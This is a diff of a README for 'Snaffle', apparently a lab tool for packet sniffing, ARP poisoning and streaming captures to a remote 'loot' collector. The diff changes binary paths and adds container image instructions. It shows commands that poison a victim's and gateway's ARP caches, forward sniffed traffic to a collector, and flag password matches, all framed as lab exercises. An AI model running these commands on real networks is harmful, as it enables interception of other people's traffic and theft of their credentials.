@@ -29,7 +29,7 @@ sudo dnf install -y golang libpcap-devel
 sudo apt-get install -y golang libpcap-dev
 ```
 
-Build all three programs:
+Build all three programs in `bin/`:
 
 ```bash
 make build
@@ -48,13 +48,13 @@ go build -o crackxor ./cmd/crackxor
 Start a local collector:
 
 ```bash
-./snaffle collect -l 127.0.0.1:4444 -o loot
+./bin/snaffle collect -l 127.0.0.1:4444 -o loot
 ```
 
 Send the synthetic test frame from another terminal:
 
 ```bash
-./selftest -a 127.0.0.1:4444
+./bin/selftest -a 127.0.0.1:4444
 ```
 
 The collector writes a PCAP under `loot/` and logs an HTTP request and a heuristic `password` match. Stop both programs with **Ctrl-C**.
@@ -63,20 +63,20 @@ The collector writes a PCAP under `loot/` and logs an HTTP request and a heurist
 
 ```bash
 # List capture interfaces
-./snaffle ifaces
+./bin/snaffle ifaces
 
 # Capture only to a local PCAP
-sudo ./snaffle sniff -i eth0 -f 'tcp port 80' -w capture.pcap
+sudo ./bin/snaffle sniff -i eth0 -f 'tcp port 80' -w capture.pcap
 
 # Capture and stream to a collector
-sudo ./snaffle sniff -i eth0 -a 192.168.56.10:4444 -f 'tcp or udp'
+sudo ./bin/snaffle sniff -i eth0 -a 192.168.56.10:4444 -f 'tcp or udp'
 
 # Run a collector on the lab interface
-./snaffle collect -l 192.168.56.10:4444 -o loot
+./bin/snaffle collect -l 192.168.56.10:4444 -o loot
 
 # Poison a victim and its gateway/server on one IPv4 subnet
 # Enable and restore IP forwarding separately as described in LAB_GUIDE.md.
-sudo ./snaffle arp -i eth0 -t 192.168.56.20 -g 192.168.56.30 -p 2s
+sudo ./bin/snaffle arp -i eth0 -t 192.168.56.20 -g 192.168.56.30 -p 2s
 ```
 
 `-f` accepts a standard BPF filter. When streaming, Snaffle appends exclusions for the collector's addresses to reduce capture feedback loops. If `-w` already exists, Snaffle creates a new session-specific file instead of overwriting it. Reconnects also create new files.
@@ -89,11 +89,11 @@ Plain TCP is the default for simple local labs. Optional TLS uses Go's standard 
 
 ```bash
 # Collector with a server certificate
-./snaffle collect -l 192.168.56.10:4444 -o loot \
+./bin/snaffle collect -l 192.168.56.10:4444 -o loot \
   -tls-cert server-cert.pem -tls-key server-key.pem
 
 # Sniffer authenticating that server through a lab CA
-sudo ./snaffle sniff -i eth0 -a collector.lab:4444 \
+sudo ./bin/snaffle sniff -i eth0 -a collector.lab:4444 \
   -tls-ca lab-ca.pem -tls-server-name collector.lab
 ```
 
@@ -113,6 +113,25 @@ The optional `-k` flag applies repeating-XOR obfuscation to frame payloads. **It
 - Graceful collector shutdown and ARP restoration attempts after cancellation or poisoning errors.
 
 Defaults are intended for small labs, not unbounded production traffic. Use `snaffle <command> -h` to view all limits and options. Successful ARP restoration transmission is not proof that another host updated its cache; verify with `ip neigh`.
+
+## Container packages
+
+Release `v1.0.0` publishes Linux amd64 images for all three programs:
+
+| Program | Image |
+|---|---|
+| `snaffle` | `ghcr.io/anouarmohamed/snaffle:v1.0.0` |
+| `selftest` | `ghcr.io/anouarmohamed/snaffle-selftest:v1.0.0` |
+| `crackxor` | `ghcr.io/anouarmohamed/snaffle-crackxor:v1.0.0` |
+
+For example, run a collector with an output directory on the host:
+
+```bash
+docker run --rm -p 4444:4444 -v "$PWD/loot:/loot" \
+  ghcr.io/anouarmohamed/snaffle:v1.0.0 collect -l 0.0.0.0:4444 -o /loot
+```
+
+Live capture and ARP inside a container need access to the lab host's network interface and packet capabilities. The Fedora VM guide uses native binaries for those exercises.
 
 ## Tests
 
